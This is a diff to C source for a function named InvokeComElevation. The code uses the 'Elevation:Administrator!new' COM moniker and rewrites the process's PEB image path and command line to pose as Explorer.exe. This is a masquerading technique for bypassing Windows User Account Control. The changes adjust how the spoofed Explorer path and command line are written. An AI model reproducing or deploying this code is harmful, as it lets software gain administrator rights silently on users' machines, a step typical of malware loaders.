@@ -4,8 +4,7 @@
 #include "winapi_loader.h"
 #include <unknwn.h>
 
-STRINGW(explorer, "explorer")
-STRINGW(explorer_exe, "explorer.exe")
+STRINGW(explorer_exe, "Explorer.EXE")
 STRINGW(moniker, "Elevation:Administrator!new:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}")
 
 STRINGW(ole32_dll, "ole32.dll")
@@ -49,9 +48,7 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
 
     int len = 0;
     for (int i = 0; i < windir_val_len; i++) {
-        WCHAR c = windir_val[i];
-        if (i > 1 && c >= L'A' && c <= L'Z') c += 0x20;
-        chExpl[len++] = c;
+        chExpl[len++] = windir_val[i];
     }
 
     chExpl[len++] = L'\\';
@@ -80,7 +77,7 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
     UNICODE_STRING origBaseDllName = {0};
 
     InitUnicodeString(&peb->ProcessParameters->ImagePathName, chExpl);
-    InitUnicodeString(&peb->ProcessParameters->CommandLine, explorer);
+    InitUnicodeString(&peb->ProcessParameters->CommandLine, chExpl);
 
     PLIST_ENTRY pStart = (PLIST_ENTRY)peb->Ldr->Reserved2[1]; 
 
